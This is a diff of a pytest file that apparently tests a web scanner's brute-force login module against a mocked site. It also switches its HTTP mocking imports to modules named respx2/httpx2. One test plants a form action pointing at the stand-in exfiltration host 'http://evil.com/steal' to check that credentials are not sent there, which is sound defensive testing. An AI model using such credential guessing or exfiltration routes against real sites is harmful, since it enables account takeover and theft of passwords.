@@ -1,8 +1,7 @@
 from unittest.mock import AsyncMock, patch
 
 import pytest
-import respx
-import httpx
+import respx2
 import httpx2
 
 from wapitiCore.net.classes import CrawlerConfiguration
@@ -55,7 +54,7 @@ async def test_must_attack():
 
 
 @pytest.mark.asyncio
-@respx.mock
+@respx2.mock
 @patch.object(ModuleBruteLoginForm, "check_success_auth", side_effect=lambda c: "You are logged in" in c)
 @patch.object(ModuleBruteLoginForm, "get_passwords", return_value=["password", "admin"])
 @patch.object(ModuleBruteLoginForm, "get_usernames", return_value=["user", "admin"])
@@ -63,11 +62,11 @@ async def test_login_success(_, __, ___):
     def login_callback(request):
         data = request.content.decode()
         if "username=admin" in data and "password=admin" in data:
-            return httpx.Response(200, text=LOGIN_SUCCESS_PAGE)
-        return httpx.Response(200, text=LOGIN_FAILURE_PAGE)
+            return httpx2.Response(200, text=LOGIN_SUCCESS_PAGE)
+        return httpx2.Response(200, text=LOGIN_FAILURE_PAGE)
 
-    respx.get("http://perdu.com/login").mock(return_value=httpx.Response(200, text=LOGIN_FORM_HTML))
-    respx.post("http://perdu.com/login").mock(side_effect=login_callback)
+    respx2.get("http://perdu.com/login").mock(return_value=httpx2.Response(200, text=LOGIN_FORM_HTML))
+    respx2.post("http://perdu.com/login").mock(side_effect=login_callback)
 
     persister = AsyncMock()
 
@@ -99,7 +98,7 @@ async def test_login_success(_, __, ___):
 
 
 @pytest.mark.asyncio
-@respx.mock
+@respx2.mock
 @patch.object(ModuleBruteLoginForm, "check_success_auth", side_effect=lambda c: "You are logged in" in c)
 @patch.object(ModuleBruteLoginForm, "get_passwords", return_value=["password", "admin"])
 @patch.object(ModuleBruteLoginForm, "get_usernames", return_value=["user", "admin"])
@@ -107,8 +106,8 @@ async def test_form_posting_to_foreign_host_is_skipped(_, __, ___):
     """Passwords are not sent to a host the login page chose outside of the target."""
     foreign_form = LOGIN_FORM_HTML.replace('action="/login"', 'action="http://evil.com/steal"')
     assert foreign_form != LOGIN_FORM_HTML
-    respx.get("http://perdu.com/login").mock(return_value=httpx.Response(200, text=foreign_form))
-    steal_route = respx.post("http://evil.com/steal").mock(return_value=httpx.Response(200, text=LOGIN_SUCCESS_PAGE))
+    respx2.get("http://perdu.com/login").mock(return_value=httpx2.Response(200, text=foreign_form))
+    steal_route = respx2.post("http://evil.com/steal").mock(return_value=httpx2.Response(200, text=LOGIN_SUCCESS_PAGE))
 
     persister = AsyncMock()
     request = Request(
